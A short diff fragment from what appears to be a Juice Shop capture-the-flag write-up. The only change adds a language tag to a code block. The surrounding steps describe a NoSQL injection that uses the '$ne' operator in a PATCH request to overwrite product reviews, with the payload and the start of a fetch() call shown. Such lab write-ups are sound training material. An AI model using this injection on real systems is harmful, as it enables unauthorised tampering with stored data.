@@ -5,7 +5,7 @@
 2. Find a review ID to target
 3. Craft a NoSQL injection payload using `$ne` operator: `{ "id": { "$ne": -1 }, "message": "injected" }`
 4. Send a PATCH request with the payload to `/rest/products/reviews`
- - ```
+ - ```javascript
     fetch('https://ctf.juice.cyber.epitest.eu/rest/products/reviews', {
         method: 'PATCH',
         headers: { 'Content-Type': 'application/json' },
